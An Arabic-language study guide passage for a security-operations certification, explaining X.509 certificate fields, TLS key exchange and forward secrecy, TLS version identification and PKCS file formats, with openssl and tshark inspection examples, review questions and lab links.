+| الحقل | المعنى | ما يبحث عنه المحلل |
+|---|---|---|
+| Version | v3 عادةً | v1 قديم بلا امتدادات |
+| Serial Number | رقم فريد لدى الـ CA | يُستخدم في الإلغاء (CRL/OCSP) والبحث |
+| Signature Algorithm | خوارزمية توقيع الـ CA | sha256WithRSAEncryption أو ecdsa-with-SHA256؛ SHA-1 أو MD5 علامة ضعف |
+| Issuer | الـ CA المُصدرة | هل هي متوقعة لهذا النطاق؟ |
+| Validity (Not Before / Not After) | فترة الصلاحية | شهادة صادرة أمس لنطاق مشبوه، أو منتهية |
+| Subject | صاحب الشهادة (CN، O...) | في الشهادات الحديثة كثيراً ما يحمل CN فقط |
+| Subject Public Key Info | المفتاح العام وخوارزميته وحجمه | RSA أقل من 2048 بت ضعيف |
+| Extensions | امتدادات v3 | أدناه |
+| Signature | توقيع الـ CA على كل ما سبق | يُتحقق منه بالمفتاح العام للـ CA |
+
+**الامتدادات المهمة:**
+
+- **Subject Alternative Name (SAN):** الأسماء التي تغطيها الشهادة (DNS وIP وبريد). **المتصفحات الحديثة تعتمد على SAN** لا على CN في مطابقة الاسم. وقد تحتوي Wildcard (`*.corp.example.com` يغطي مستوى واحداً فقط).
+- **Basic Constraints:** `CA:TRUE` (يُسمح لها بإصدار شهادات) أو `CA:FALSE` لشهادات النهاية؛ و`pathlen` لعمق السلسلة. شهادة نهاية بـ `CA:TRUE` خطأ خطير.
+- **Key Usage:** الاستخدامات التشفيرية المسموحة (digitalSignature، keyEncipherment، keyCertSign، cRLSign).
+- **Extended Key Usage (EKU):** الأغراض: TLS Web Server Authentication، Client Authentication، Code Signing، Email Protection.
+- **CRL Distribution Points** و**Authority Information Access (AIA)** (عنوان خدمة OCSP وعنوان تنزيل شهادة المُصدر).
+- **Authority/Subject Key Identifier:** لربط الشهادة بمُصدرها في السلسلة.
+- **SCTs** (Certificate Transparency) في الشهادات العامة.
+
+**أنواع التحقق في الشهادات العامة:** **DV** (التحقق من التحكم في النطاق فقط، آلي وسريع وغالباً مجاني)، و**OV** (التحقق من المؤسسة)، و**EV** (تحقق موسع). وللمحلل: معظم مواقع الـ Phishing تستخدم شهادات DV صالحة.
+
+**صيغ الملفات:** `.pem`/`.crt`/`.cer` (شهادة، PEM أو DER)، و`.der`، و`.p7b` (سلسلة شهادات بلا مفتاح خاص، PKCS #7)، و`.pfx`/`.p12` (شهادة **مع المفتاح الخاص** محمية بكلمة مرور، PKCS #12)، و`.key` (مفتاح خاص)، و`.csr` (طلب توقيع، PKCS #10). انظر 2.11.e.
+
+**الشهادات في المراقبة:** شهادة **ذاتية التوقيع** (Issuer = Subject) على خدمة إنترنت، أو **حديثة جداً**، أو بقيم افتراضية لأدوات معروفة (مثل `O=Internet Widgits Pty Ltd`، القيمة الافتراضية في OpenSSL)، أو بمدة صلاحية غير مألوفة، أو باسم لا يطابق SNI: كلها مؤشرات تستحق التحقيق؛ والبحث في سجلات CT عن شهادات صدرت لنطاقات تشبه نطاقك يكشف مواقع تصيد قبل استخدامها.
+
+#### مثال عملي
+
+سيناريو: حساس Zeek سجل شهادة لاتصال مشبوه. استخرجها من الالتقاط واقرأ حقولها:
+
+```bash
+tshark -r beacon.pcap -Y 'tls.handshake.certificate' -T fields -e tls.handshake.certificate | head -1 | xxd -r -p > srv.der
+openssl x509 -inform der -in srv.der -noout -text | grep -E "Version|Serial|Signature Algorithm|Issuer:|Not Before|Not After|Subject:|Public-Key|CA:|DNS:" | head -12
+```
+
+```text
+        Version: 3 (0x2)
+        Serial Number: 4c:1e:0a:...:91
+        Signature Algorithm: sha256WithRSAEncryption
+        Issuer: C = AU, ST = Some-State, O = Internet Widgits Pty Ltd
+            Not Before: Dec 28 10:11:02 2026 GMT
+            Not After : Dec 28 10:11:02 2027 GMT
+        Subject: C = AU, ST = Some-State, O = Internet Widgits Pty Ltd
+                Public-Key: (2048 bit)
+                CA:TRUE
+```
+
+(التقاط الشهادة ممكن في TLS 1.2؛ في TLS 1.3 تكون مشفرة. المخرجات تمثيلية.) التحليل: Issuer = Subject (ذاتية التوقيع)، وقيم OpenSSL الافتراضية، وصادرة قبل يومين، و`CA:TRUE` على شهادة Server، ولا SAN: شهادة مولدة آلياً على عجل، نمط معتاد لـ Servers C2 غير المهيأة. يدعم ذلك الحكم بأن الاتصال ضار مع بقية المؤشرات.
+
+#### الأخطاء الشائعة
+
+- مطابقة اسم الموقع بـ CN وإهمال SAN.
+- الظن أن الـ Wildcard يغطي كل المستويات (`*.example.com` لا يغطي `a.b.example.com`).
+- إرسال ملف `.pfx` بالبريد على أنه «الشهادة»؛ هو يحتوي المفتاح الخاص.
+- اعتبار الشهادة الصالحة من CA عامة دليلاً على الشرعية.
+
+#### استكشاف الأعطال
+
+- **«Hostname mismatch»:** الاسم غير موجود في SAN؛ أعد إصدار الشهادة بالأسماء الصحيحة.
+- **سلسلة ناقصة على بعض العملاء فقط:** الـ Server لا يرسل الوسيطة، وبعض العملاء يجلبونها عبر AIA وبعضهم لا.
+- **الشهادة «غير صالحة بعد»:** ساعة العميل أو الـ Server خاطئة (Not Before في المستقبل)؛ راجع NTP.
+
+#### نقاط مهمة للامتحان
+
+- X.509 v3 هو معيار الشهادات؛ الحقول: الإصدار والرقم التسلسلي وخوارزمية التوقيع والمُصدر والصلاحية والموضوع والمفتاح العام والامتدادات والتوقيع.
+- SAN هو المرجع لأسماء النطاقات، وBasic Constraints يحدد هل الشهادة CA.
+- Key Usage وEKU يحددان الاستخدامات المسموحة.
+- ذاتية التوقيع والحديثة والقيم الافتراضية مؤشرات تحقيق.
+
+#### أسئلة مراجعة
+
+1. ما الحقل الذي تعتمد عليه المتصفحات الحديثة لمطابقة اسم النطاق؟
+<details><summary>الإجابة</summary>Subject Alternative Name (SAN).</details>
+
+2. كيف تعرف أن الشهادة ذاتية التوقيع؟
+<details><summary>الإجابة</summary>حقل Issuer يطابق Subject، وموقعة بمفتاحها الخاص دون CA خارجية.</details>
+
+3. ما معنى `CA:TRUE` في Basic Constraints؟
+<details><summary>الإجابة</summary>أن الشهادة لسلطة شهادات يُسمح لها بإصدار شهادات أخرى.</details>
+
+4. أي حقل يُستخدم للبحث عن الشهادة في قائمة الإلغاء؟
+<details><summary>الإجابة</summary>الرقم التسلسلي (Serial Number) مع المُصدر.</details>
+
+5. لماذا لا ترى الشهادة في التقاط TLS 1.3؟
+<details><summary>الإجابة</summary>لأن TLS 1.3 يشفّر رسالة الشهادة ضمن الـ Handshake بعد ServerHello.</details>
+
+#### اللابات وبنك الأسئلة
+
+- [Lab 02-05: أساسيات PKI وTLS: بناء CA مختبرية من مستويين وقراءة X.509 وPKCS ومقارنة Cipher suites في TLS 1.2 و1.3](../../../security/ccna-cybersecurity/02-security-monitoring/labs/ccnacbr-lab-02-05-pki-tls-certificate-components/README.md) — المستوى الأساسي.
+- [Lab 02-10: استكشاف أعطال TLS والشهادات: عشر شهادات معطوبة وخمس تذاكر Server](../../../security/ccna-cybersecurity/02-security-monitoring/labs/ccnacbr-lab-02-10-tls-certificate-troubleshooting/README.md) — المستوى المتوسط.
+- [Lab 02-13: حادثة PKI: فحص TLS المعتمد مقابل MITM ضار مقابل شهادة صادرة خطأً — الاسم نفسه وأربع هويات](../../../security/ccna-cybersecurity/02-security-monitoring/labs/ccnacbr-lab-02-13-pki-incident-tls-interception/README.md) — المستوى المتقدم.
+- بنك الأسئلة: [22 سؤالاً تدريبياً أصلياً لهذا الموضوع](../../../questions/ccnacbr-200-201-v1.2/2.11.b.yaml)، وتظهر أيضاً في [محاكي الامتحانات](../../../exam/index.html).
+- [وحدة 02: المراقبة الأمنية (Security Monitoring)](../../../security/ccna-cybersecurity/02-security-monitoring/README.md) للشرح بالإنجليزية.
+
+
+<a id="topic-2.11.c"></a>
+### 2.11.c — تبادل المفاتيح (Key exchange)
+
+#### الشرح
+
+**تبادل المفاتيح (Key exchange)** هو الجزء من الـ Handshake الذي يتيح للعميل والـ Server **الاتفاق على مفتاح متماثل سري** يُشفّر به باقي الاتصال، عبر شبكة يراقبها الجميع، دون أن يستطيع المتنصت معرفته. وهو الحل العملي لمشكلة توزيع المفتاح في التشفير المتماثل (2.10). الطرق الرئيسية:
+
+**1) نقل المفتاح بـ RSA (RSA key transport):** العميل يولد سراً عشوائياً (Pre-master secret)، ويشفره **بالمفتاح العام للـ Server** من شهادته، ويرسله. الـ Server يفكه بمفتاحه الخاص. بسيط، لكن عيبه الجوهري: **لا سرية أمامية (No forward secrecy)**: من يسجل الحركة اليوم ويحصل على المفتاح الخاص للـ Server لاحقاً (سرقة، أو أمر قضائي، أو تسريب) يفك **كل** الـ Sessions المسجلة. **أُزيل من TLS 1.3**.
+
+**2) Diffie-Hellman (DH):** الطرفان يتبادلان **قيماً عامة** محسوبة من أسرار خاصة لكل منهما، ويحسب كل طرف من قيمته الخاصة وقيمة الآخر العامة **السر المشترك نفسه**، دون أن يعبر هذا السر الشبكة. المتنصت يرى القيم العامة فقط، واستنتاج السر منها صعب حسابياً (مشكلة اللوغاريتم المتقطع).
+
+- **DHE / ECDHE (Ephemeral):** القيم **مؤقتة** تُولد من جديد لكل Session وتُحذف بعدها، فتتحقق **السرية الأمامية التامة (PFS – Perfect Forward Secrecy)**: اختراق المفتاح الخاص للشهادة لاحقاً لا يكشف الـ Sessions السابقة، لأن مفاتيحها لم تكن مشتقة منه.
+- **ECDHE** يستخدم المنحنيات الإهليلجية (مثل X25519 وsecp256r1/P-256): نفس القوة بمفاتيح أقصر وحساب أسرع، وهو **الأكثر استخداماً اليوم** والإلزامي عملياً في TLS 1.3.
+- DH الثابت (Static) بلا Ephemeral لا يوفر سرية أمامية ونادر.
+
+**مشكلة DH وحده: الوسيط.** DH لا يثبت **هوية** من تتبادل معه؛ قد يتبادل كل طرف مع مهاجم وسيط. لذلك **يُوقّع الـ Server قيمته العامة بمفتاحه الخاص** (المصادقة بالشهادة: RSA أو ECDSA)، فيتأكد العميل أن القيمة جاءت من صاحب الشهادة. وهذا هو معنى `ECDHE_RSA`: تبادل بـ ECDHE، ومصادقة بتوقيع RSA.
+
+**3) المفاتيح المشتركة مسبقاً (PSK):** مفتاح متفق عليه مسبقاً (في بعض أجهزة IoT، واستئناف الـ Sessions في TLS 1.3). وفي **IPsec** يتم تبادل المفاتيح عبر **IKE** (IKEv2) باستخدام DH أيضاً، مع مجموعات DH (DH groups) محددة في الإعداد، مثل group 14 (‏2048 بت) أو 19/20 (منحنيات إهليلجية)؛ والمجموعات 1 و2 و5 ضعيفة.
+
+**4) نحو ما بعد الكم:** الحواسيب الكمية المستقبلية القادرة قد تكسر RSA وDH وECDH. لذلك بدأ نشر **تبادل مفاتيح هجين** يجمع ECDHE مع خوارزمية مقاومة للكم (مثل ML-KEM الذي وحّدته NIST في 2024) في المتصفحات والـ Servers الكبرى؛ والدافع: حماية اليوم من «سجّل الآن وفك لاحقاً» (Harvest now, decrypt later).
+
+| الطريقة | السرية الأمامية | الحالة في TLS 1.3 | ملاحظات |
+|---|---|---|---|
+| RSA key transport | لا | مُزال | فك الحركة المسجلة ممكن بالمفتاح الخاص |
+| DH ثابت | لا | مُزال | نادر |
+| DHE | نعم | مسموح (مجموعات ffdhe) | أبطأ |
+| ECDHE | نعم | الأساس | X25519 وP-256 شائعة |
+| هجين ECDHE + ML-KEM | نعم ومقاوم للكم | قيد الانتشار | خطوة انتقالية |
+
+**الأثر على المراقبة:** مع ECDHE **لا يمكن** للـ IDS فك حركة TLS سلبياً حتى لو أُعطي المفتاح الخاص للـ Server (بخلاف RSA key transport الذي كانت بعض الأدوات تفكه بذلك). لذلك فك التشفير اليوم يتطلب **وسيطاً فعالاً** (Proxy/NGFW) أو تصدير مفاتيح الـ Sessions من الطرف (ملف SSLKEYLOGFILE في المختبر).
+
+#### مثال عملي
+
+سيناريو: مقارنة مصافحتين في Wireshark (مختبر، مخرجات تمثيلية):
+
+```text
+Session A (TLS 1.2)
+  ServerHello: Cipher Suite: TLS_RSA_WITH_AES_128_GCM_SHA256 (0x009c)
+  ClientKeyExchange: RSA Encrypted PreMaster Secret (256 bytes)
+
+Session B (TLS 1.3)
+  ClientHello: supported_groups: x25519, secp256r1 ; key_share: x25519 (32 bytes)
+  ServerHello: Cipher Suite: TLS_AES_128_GCM_SHA256 (0x1301) ; key_share: x25519
+```
+
+التحليل: الـ Session A تستخدم نقل المفتاح بـ RSA: لا سرية أمامية، وإن سُرق المفتاح الخاص للـ Server يوماً فكل ما سُجل منها يُفك. والـ Session B تستخدم ECDHE على X25519 (عبر `key_share`) بسرية أمامية، ولا يُفك تسجيلها حتى بالمفتاح الخاص. التوصية: تعطيل مجموعات `TLS_RSA_*` على الـ Server. وفي المختبر، يمكن فك الـ Session B في Wireshark بتصدير مفاتيح الـ Session من المتصفح عبر متغير البيئة `SSLKEYLOGFILE` فقط.
+
+#### الأخطاء الشائعة
+
+- الظن أن DH يُرسل السر المشترك عبر الشبكة.
+- الظن أن ECDHE وحده يمنع الوسيط دون مصادقة بالشهادة.
+- محاولة فك TLS حديث سلبياً بالمفتاح الخاص للـ Server.
+- استخدام مجموعات DH ضعيفة (1 أو 2 أو 5) في IPsec.
+
+#### استكشاف الأعطال
+
+- **فشل Tunnel IPsec في المرحلة الأولى:** عدم تطابق مجموعة DH أو الخوارزميات بين الطرفين؛ قارن مقترحات IKE في السجلات.
+- **عملاء قدامى يفشلون بعد تعطيل RSA key transport:** لا يدعمون ECDHE؛ حدّثهم أو اعزلهم.
+- **أداة فك سلبي لا تعمل:** الـ Sessions بـ ECDHE؛ استخدم فك تشفير فعالاً أو ملفات مفاتيح الـ Session في المختبر.
+
+#### نقاط مهمة للامتحان
+
+- تبادل المفاتيح يتيح الاتفاق على مفتاح متماثل عبر شبكة غير آمنة.
+- RSA key transport بلا سرية أمامية؛ DHE/ECDHE توفر PFS.
+- DH يحتاج مصادقة (توقيع بالشهادة) لمنع الوسيط.
+- TLS 1.3 يفرض (EC)DHE؛ وIPsec يستخدم IKE مع مجموعات DH.
+
+#### أسئلة مراجعة
+
+1. ما السرية الأمامية التامة؟
+<details><summary>الإجابة</summary>خاصية تجعل اختراق المفتاح الخاص طويل الأمد لاحقاً غير كافٍ لفك الـ Sessions السابقة، لأن مفاتيحها اشتُقت من قيم مؤقتة حُذفت.</details>
+
+2. لماذا لا يوفر RSA key transport سرية أمامية؟
+<details><summary>الإجابة</summary>لأن السر يُرسل مشفراً بالمفتاح العام للـ Server، فمن يملك المفتاح الخاص لاحقاً يفك السر من الحركة المسجلة.</details>
+
+3. كيف يمنع TLS هجوم الوسيط على تبادل DH؟
+<details><summary>الإجابة</summary>بتوقيع الـ Server لقيمته العامة بمفتاحه الخاص المرتبط بشهادة موثوقة، فيتحقق العميل من مصدرها.</details>
+
+4. ما الطريقة التي يستخدمها IPsec لتبادل المفاتيح؟
+<details><summary>الإجابة</summary>IKE (عادة IKEv2) المبني على Diffie-Hellman بمجموعات DH محددة.</details>
+
+5. لماذا لا يستطيع IDS فك TLS 1.3 سلبياً حتى مع المفتاح الخاص للـ Server؟
+<details><summary>الإجابة</summary>لأن مفاتيح الـ Session مشتقة من تبادل ECDHE مؤقت، والمفتاح الخاص يُستخدم للتوقيع فقط لا لنقل السر.</details>
+
+#### اللابات وبنك الأسئلة
+
+- [Lab 02-05: أساسيات PKI وTLS: بناء CA مختبرية من مستويين وقراءة X.509 وPKCS ومقارنة Cipher suites في TLS 1.2 و1.3](../../../security/ccna-cybersecurity/02-security-monitoring/labs/ccnacbr-lab-02-05-pki-tls-certificate-components/README.md) — المستوى الأساسي.
+- [Lab 02-10: استكشاف أعطال TLS والشهادات: عشر شهادات معطوبة وخمس تذاكر Server](../../../security/ccna-cybersecurity/02-security-monitoring/labs/ccnacbr-lab-02-10-tls-certificate-troubleshooting/README.md) — المستوى المتوسط.
+- [Lab 02-13: حادثة PKI: فحص TLS المعتمد مقابل MITM ضار مقابل شهادة صادرة خطأً — الاسم نفسه وأربع هويات](../../../security/ccna-cybersecurity/02-security-monitoring/labs/ccnacbr-lab-02-13-pki-incident-tls-interception/README.md) — المستوى المتقدم.
+- بنك الأسئلة: [22 سؤالاً تدريبياً أصلياً لهذا الموضوع](../../../questions/ccnacbr-200-201-v1.2/2.11.c.yaml)، وتظهر أيضاً في [محاكي الامتحانات](../../../exam/index.html).
+- [وحدة 02: المراقبة الأمنية (Security Monitoring)](../../../security/ccna-cybersecurity/02-security-monitoring/README.md) للشرح بالإنجليزية.
+
+<a id="topic-2.11.d"></a>
+### 2.11.d — إصدار البروتوكول (Protocol version)
+
+#### الشرح
+
+**إصدار البروتوكول (Protocol version)** يحدد قواعد الـ Handshake والخوارزميات المسموحة وآليات الحماية؛ وهو من أول ما يقيّمه المحلل في سيناريو اتصال آمن. تاريخ موجز:
+
+| الإصدار | السنة | المعيار | الحالة |
+|---|---|---|---|
+| SSL 2.0 | 1995 | (Netscape) | محظور (RFC 6176)، مكسور |
+| SSL 3.0 | 1996 | RFC 6101 (تاريخي) | محظور (RFC 7568)، عرضة لـ POODLE |
+| TLS 1.0 | 1999 | RFC 2246 | **مهمل رسمياً** (RFC 8996، 2021) |
+| TLS 1.1 | 2006 | RFC 4346 | **مهمل رسمياً** (RFC 8996) |
+| TLS 1.2 | 2008 | RFC 5246 | مقبول مع مجموعات قوية (ECDHE وAEAD) |
+| TLS 1.3 | 2018 | RFC 8446 | **الموصى به** |
+
+**أهم تحسينات TLS 1.3:** Handshake أسرع (رحلة ذهاب وعودة واحدة 1-RTT، و0-RTT اختيارية لاستئناف الـ Sessions مع مخاطر إعادة التشغيل Replay)، وإزالة الخوارزميات الضعيفة كلها (RSA key transport وCBC وRC4 وSHA-1 وضغط TLS وإعادة التفاوض)، وفرض السرية الأمامية، و**تشفير معظم الـ Handshake** بما فيها الشهادة، وحماية مدمجة من هجمات الخفض.
+
+**كيف تقرأ الإصدار في الالتقاط؟** هناك فخ: في TLS 1.3، لأسباب توافق مع أجهزة وسيطة قديمة، يحمل حقل `legacy_version` في ClientHello وServerHello القيمة **0x0303 (TLS 1.2)**، ويُعلن الإصدار الحقيقي في امتداد **`supported_versions`** (القيمة 0x0304 = TLS 1.3). وطبقة السجل (Record layer) قد تحمل 0x0301. فمن ينظر إلى الحقل الأول فقط سيظن خطأً أن الاتصال TLS 1.2. والقيم: 0x0300 = SSL 3.0، و0x0301 = TLS 1.0، و0x0302 = TLS 1.1، و0x0303 = TLS 1.2، و0x0304 = TLS 1.3.
+
+**الأهمية الأمنية:**
+
+- **الثغرات المرتبطة بالإصدار:** POODLE (SSL 3.0)، وBEAST (TLS 1.0 مع CBC)، وهجمات الخفض على الأنظمة التي تقبل إصدارات قديمة.
+- **الامتثال:** معايير مثل PCI DSS تطلب عدم استخدام SSL والإصدارات المبكرة من TLS؛ وكثير من الـ Policies تفرض TLS 1.2 حداً أدنى.
+- **الكشف:** عميل يتصل بـ TLS 1.0 في شبكة حديثة قد يكون جهازاً قديماً غير مرقع أو أداة ضارة مكتوبة بمكتبة قديمة؛ والإصدار جزء من بصمة JA3.
+- **الرؤية:** الانتقال إلى TLS 1.3 يقلل ما تراه أدوات المراقبة السلبية (الشهادة مشفرة)، فتعتمد أكثر على SNI والبصمات والسلوك.
+- وينطبق مفهوم الإصدار على بروتوكولات أخرى: **SSHv1** مكسور ويجب استخدام SSHv2، و**SNMPv1/v2c** بلا تشفير وبـ Community strings نصية مقابل **SNMPv3** بالمصادقة والتشفير، و**SMBv1** (استغلته WannaCry عبر EternalBlue) يجب تعطيله لصالح SMBv3، و**IKEv1** مقابل IKEv2.
+
+#### مثال عملي
+
+سيناريو: ClientHello وServerHello ملتقطان (حقول Wireshark، تمثيلية). ما الإصدار الفعلي؟
+
+```text
+Transport Layer Security
+  TLSv1.3 Record Layer: Handshake Protocol: Server Hello
+    Version: TLS 1.0 (0x0301)             <- record layer
+    Handshake Protocol: Server Hello
+      Version: TLS 1.2 (0x0303)           <- legacy_version
+      Cipher Suite: TLS_AES_256_GCM_SHA384 (0x1302)
+      Extension: supported_versions
+        Supported Version: TLS 1.3 (0x0304)   <- the real negotiated version
+      Extension: key_share  Group: x25519
+```
+
+الإصدار الفعلي **TLS 1.3**: يدل عليه امتداد `supported_versions` = 0x0304، وتؤكده مجموعة الشيفرات `TLS_AES_256_GCM_SHA384` (صيغة 1.3) ووجود `key_share`. والقيمتان 0x0301 و0x0303 للتوافق فقط. وفي Wireshark يمكن تصفية الاتصالات القديمة بمرشح مثل `tls.handshake.version < 0x0303 && !tls.handshake.extensions.supported_version` لإيجاد ما يُتفاوض عليه بإصدار أقدم من 1.2 (يُراجع المرشح حسب إصدار Wireshark).
+
+#### الأخطاء الشائعة
+
+- قراءة 0x0303 في ServerHello على أنها TLS 1.2 دون النظر إلى `supported_versions`.
+- إبقاء TLS 1.0 و1.1 «للتوافق» دون جرد العملاء الذين يحتاجونهما.
+- نسيان الإصدارات القديمة في بروتوكولات أخرى (SMBv1، SNMPv2c، SSHv1).
+- الخلط بين «SSL» كاسم شائع وبين البروتوكول الفعلي؛ ما يُسمى «SSL certificate» اليوم يُستخدم مع TLS.
+
+#### استكشاف الأعطال
+
+- **أجهزة قديمة تفشل بعد تعطيل TLS 1.0:** اجمع أولاً إحصاء الإصدارات المستخدمة من سجلات الـ Server أو Zeek `ssl.log`، ثم ارقِّ أو اعزل.
+- **جهاز وسيط يقطع اتصالات TLS 1.3:** جهاز قديم لا يفهم الإصدار؛ حدّثه أو راجع Policy الفحص فيه.
+- **أداة فحص تقول TLS 1.2 والمتصفح يقول 1.3:** الأداة لا تدعم 1.3 أو تقرأ الحقل القديم.
+
+#### نقاط مهمة للامتحان
+
+- SSL 2.0/3.0 محظوران، وTLS 1.0/1.1 مهملان رسمياً (RFC 8996)، وTLS 1.2 مقبول بمجموعات قوية، وTLS 1.3 الموصى به.
+- TLS 1.3: Handshake 1-RTT، وتشفير الشهادة، وسرية أمامية إلزامية، وإزالة الخوارزميات الضعيفة.
+- الإصدار الحقيقي لـ TLS 1.3 في امتداد supported_versions (0x0304)، لا في legacy_version (0x0303).
+- المفهوم نفسه في SSHv2 وSNMPv3 وSMBv3 وIKEv2.
+
+#### أسئلة مراجعة
+
+1. ما القيمة السداسية عشرية لـ TLS 1.2 وTLS 1.3؟
+<details><summary>الإجابة</summary>0x0303 لـ TLS 1.2، و0x0304 لـ TLS 1.3.</details>
+
+2. أين تجد الإصدار الفعلي لاتصال TLS 1.3 في الالتقاط؟
+<details><summary>الإجابة</summary>في امتداد supported_versions في ServerHello.</details>
+
+3. اذكر تحسينين أمنيين في TLS 1.3.
+<details><summary>الإجابة</summary>فرض السرية الأمامية وإزالة الخوارزميات الضعيفة (وكذلك تشفير الشهادة والحماية من الخفض).</details>
+
+4. ما الثغرة الشهيرة المرتبطة بـ SSL 3.0؟
+<details><summary>الإجابة</summary>POODLE.</details>
+
+5. ما الإصدار الذي يجب استخدامه من SNMP ولماذا؟
+<details><summary>الإجابة</summary>SNMPv3 لأنه يوفر المصادقة والتشفير، بخلاف v1/v2c اللذين يرسلان Community strings نصاً واضحاً.</details>
+
+#### اللابات وبنك الأسئلة
+
+- [Lab 02-05: أساسيات PKI وTLS: بناء CA مختبرية من مستويين وقراءة X.509 وPKCS ومقارنة Cipher suites في TLS 1.2 و1.3](../../../security/ccna-cybersecurity/02-security-monitoring/labs/ccnacbr-lab-02-05-pki-tls-certificate-components/README.md) — المستوى الأساسي.
+- [Lab 02-10: استكشاف أعطال TLS والشهادات: عشر شهادات معطوبة وخمس تذاكر Server](../../../security/ccna-cybersecurity/02-security-monitoring/labs/ccnacbr-lab-02-10-tls-certificate-troubleshooting/README.md) — المستوى المتوسط.
+- [Lab 02-13: حادثة PKI: فحص TLS المعتمد مقابل MITM ضار مقابل شهادة صادرة خطأً — الاسم نفسه وأربع هويات](../../../security/ccna-cybersecurity/02-security-monitoring/labs/ccnacbr-lab-02-13-pki-incident-tls-interception/README.md) — المستوى المتقدم.
+- بنك الأسئلة: [22 سؤالاً تدريبياً أصلياً لهذا الموضوع](../../../questions/ccnacbr-200-201-v1.2/2.11.d.yaml)، وتظهر أيضاً في [محاكي الامتحانات](../../../exam/index.html).
+- [وحدة 02: المراقبة الأمنية (Security Monitoring)](../../../security/ccna-cybersecurity/02-security-monitoring/README.md) للشرح بالإنجليزية.
+
+<a id="topic-2.11.e"></a>
+### 2.11.e — معايير PKCS (PKCS)
+
+#### الشرح
+
+**PKCS (Public-Key Cryptography Standards)** مجموعة معايير نشرتها **RSA Laboratories** بدءاً من أوائل التسعينيات لتوحيد صيغ وعمليات التشفير بالمفتاح العام، ونُقل كثير منها لاحقاً إلى معايير IETF (RFCs). في سيناريوهات الامتحان والعمل تراها غالباً في **صيغ الملفات والعمليات**: طلب شهادة، أو تصدير شهادة مع مفتاحها، أو سلسلة شهادات، أو التعامل مع HSM. الأهم منها:
+
+| المعيار | الموضوع | أين تراه عملياً |
+|---|---|---|
+| PKCS #1 | تشفير RSA وتوقيعه (صيغ المفاتيح، Padding مثل OAEP وPSS وv1.5) | `-----BEGIN RSA PRIVATE KEY-----`؛ RFC 8017 |
+| PKCS #3 | اتفاق مفاتيح Diffie-Hellman | تاريخي |
+| PKCS #5 | التشفير المعتمد على كلمة مرور (PBKDF2) | اشتقاق المفاتيح من كلمات المرور؛ RFC 8018 |
+| PKCS #7 | صيغة الرسائل المشفرة والموقعة (أصل CMS) | ملفات `.p7b`/`.p7c` لسلاسل الشهادات **دون مفتاح خاص**، وتوقيعات S/MIME؛ RFC 2315، وتطوره CMS في RFC 5652 |
+| PKCS #8 | صيغة المفتاح الخاص (لأي خوارزمية، مشفراً أو لا) | `-----BEGIN PRIVATE KEY-----` أو `-----BEGIN ENCRYPTED PRIVATE KEY-----`؛ RFC 5208/5958 |
+| PKCS #10 | طلب توقيع الشهادة (CSR) | ملف `.csr`: `-----BEGIN CERTIFICATE REQUEST-----`؛ RFC 2986 |
+| PKCS #11 | API للرموز التشفيرية (Cryptoki) | التعامل مع **HSM** والبطاقات الذكية ورموز USB |
+| PKCS #12 | تبادل المعلومات الشخصية: **شهادة + مفتاح خاص + سلسلة** في ملف واحد محمي بكلمة مرور | `.pfx`/`.p12`، لاستيراد شهادة Server أو عميل في Windows والأجهزة |
+
+**نقاط عملية وأمنية:**
+
+1. **المفتاح الخاص يولد ويبقى عند صاحبه:** الإجراء الصحيح: إنشاء زوج المفاتيح على الـ Server ← إنشاء **CSR (PKCS #10)** يحمل المفتاح العام والهوية وموقعاً بالمفتاح الخاص (إثبات الحيازة) ← إرساله إلى الـ CA ← استلام الشهادة. **لا يُرسل المفتاح الخاص إلى الـ CA أبداً**.
+2. **ملفات PKCS #12 حساسة جداً:** تحتوي المفتاح الخاص؛ كلمة المرور التي تحميها غالباً ضعيفة أو مكتوبة بجانبها. ملف `.pfx` في مشاركة ملفات عامة أو في مستودع شيفرة أو مرفق بريد = **حادثة اختراق مفتاح**: إلغاء الشهادة وإعادة الإصدار. والمهاجمون يبحثون عنها عمداً بعد الاختراق (لانتحال الخدمات أو توقيع الكود أو المصادقة بالشهادة).
+3. **PKCS #7 ليس فيه مفتاح خاص:** يُستخدم لتوزيع السلاسل بأمان.
+4. **PKCS #11 وHSM:** المفتاح يبقى داخل الـ Hardware ولا يمكن تصديره، والتطبيق يطلب العمليات (توقيع أو فك) عبر الواجهة؛ أفضل حماية لمفاتيح الـ CA وتوقيع الكود.
+5. **PKCS #1 v1.5 padding** في التشفير عرضة لهجمات Padding oracle (مثل Bleichenbacher وROBOT)؛ OAEP للتشفير وPSS للتوقيع هما الأحدث.
+6. **PKCS #5 (PBKDF2)** يطبق التمليح والتكرار لإبطاء تخمين كلمات المرور.
+
+**التعرف على الصيغة من Header الملف (PEM):**
+
+| الـ Header | المحتوى |
+|---|---|
+| `BEGIN CERTIFICATE` | شهادة X.509 |
+| `BEGIN CERTIFICATE REQUEST` | CSR (PKCS #10) |
+| `BEGIN RSA PRIVATE KEY` | مفتاح RSA خاص (PKCS #1) |
+| `BEGIN PRIVATE KEY` / `BEGIN ENCRYPTED PRIVATE KEY` | مفتاح خاص (PKCS #8) |
+| `BEGIN PKCS7` | حاوية PKCS #7 |
+| ملف ثنائي `.pfx`/`.p12` | PKCS #12 (لا يُعرض كـ PEM عادةً) |
+
+#### مثال عملي
+
+سيناريو مختبري: إنشاء CSR صحيح، ثم فحص ملف `.pfx` وُجد في مشاركة عامة أثناء تحقيق:
+
+```bash
+# 1) Correct flow: key stays local, only the CSR (PKCS #10) goes to the CA
+openssl req -new -newkey rsa:3072 -nodes -keyout web01.key -out web01.csr \
+  -subj "/CN=web01.corp.example.com" -addext "subjectAltName=DNS:web01.corp.example.com"
+openssl req -in web01.csr -noout -verify -subject
+
+# 2) Inspect a found PKCS #12 file (password requested interactively, never on the command line)
+openssl pkcs12 -in found.pfx -info -noout
+openssl pkcs12 -in found.pfx -nokeys | openssl x509 -noout -subject -issuer -enddate -ext extendedKeyUsage
+```
+
+```text
+Certificate request self-signature verify OK
+subject=CN = web01.corp.example.com
+MAC: sha256, Iteration 2048
+PKCS7 Encrypted data: ...
+Certificate bag
+Shrouded Keybag: ...                              <- a private key is inside
+subject=CN = codesign.corp.example.com
+issuer=CN = Example Issuing CA 2
+notAfter=Mar 15 23:59:59 2027 GMT
+X509v3 Extended Key Usage: Code Signing
+```
+
